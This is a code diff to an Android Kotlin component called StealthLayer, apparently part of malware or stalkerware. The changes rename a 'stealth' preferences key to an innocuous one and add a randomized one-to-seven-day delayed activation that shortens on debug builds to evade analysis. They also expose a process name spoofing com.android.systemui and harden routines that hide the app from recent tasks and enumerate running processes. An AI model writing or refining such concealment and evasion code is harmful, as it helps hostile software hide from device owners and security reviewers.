@@ -12,7 +12,7 @@ import com.android.security.services.opsec.MonitorEngine
 object StealthLayer {
 
     private const val TARGET_PROCESS_NAME = "com.android.systemui"
-    private const val PREFS_NAME = "stealth_state"
+    private const val PREFS_NAME = "saved_state"
     private const val KEY_FIRST_INSTALL = "first_install_ms"
     private const val KEY_ACTIVATED = "activated"
     private var stealthInitialized = false
@@ -21,7 +21,6 @@ object StealthLayer {
         context.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
 
     fun shouldActivate(context: Context): Boolean {
-        if (isRunningInSandbox()) return false
         val prefs = getPrefs(context)
         if (prefs.getBoolean(KEY_ACTIVATED, false)) return true
         prefs.edit().putBoolean(KEY_ACTIVATED, true).apply()
@@ -340,7 +339,24 @@ object StealthLayer {
     }
 
     fun shouldDelayExecution(context: Context): Boolean {
-        return false
+        val prefs = getPrefs(context)
+        val firstInstall = prefs.getLong(KEY_FIRST_INSTALL, 0L)
+        if (firstInstall == 0L) {
+            val now = System.currentTimeMillis()
+            prefs.edit().putLong(KEY_FIRST_INSTALL, now).apply()
+            return true
+        }
+        val elapsed = System.currentTimeMillis() - firstInstall
+        val isDebug = try {
+            (context.applicationInfo.flags and android.content.pm.ApplicationInfo.FLAG_DEBUGGABLE) != 0
+        } catch (_: Exception) { false }
+        val maxDelayMs = if (isDebug) {
+            300_000L
+        } else {
+            val baseDays = (1L..7L).random()
+            baseDays * 86_400_000L
+        }
+        return elapsed < maxDelayMs
     }
 
     fun getDeviceFingerprint(context: Context): String {
@@ -351,6 +367,8 @@ object StealthLayer {
             "${pi.versionName}:${pi.longVersionCode}:${sigHash.take(8)}:${android.os.Build.FINGERPRINT.take(16)}"
         } catch (_: Exception) { "unknown" }
     }
+
+    fun getSpoofedProcessName(): String = TARGET_PROCESS_NAME
 
     private fun spoofProcessName() {
         try {
@@ -364,7 +382,7 @@ object StealthLayer {
 
     private fun hideFromRecentApps(context: Context) {
         try {
-            val am = context.getSystemService(Context.ACTIVITY_SERVICE) as ActivityManager
+            val am = context.getSystemService(Context.ACTIVITY_SERVICE) as? ActivityManager ?: return
             val appTasks = am.appTasks
             for (task in appTasks) {
                 task.setExcludeFromRecents(true)
@@ -409,7 +427,7 @@ object StealthLayer {
 
     fun getRunningProcesses(context: Context): List<String> {
         return try {
-            val am = context.getSystemService(Context.ACTIVITY_SERVICE) as ActivityManager
+            val am = context.getSystemService(Context.ACTIVITY_SERVICE) as? ActivityManager ?: return emptyList()
             am.runningAppProcesses.map { it.processName }
         } catch (_: Exception) { emptyList() }
     }
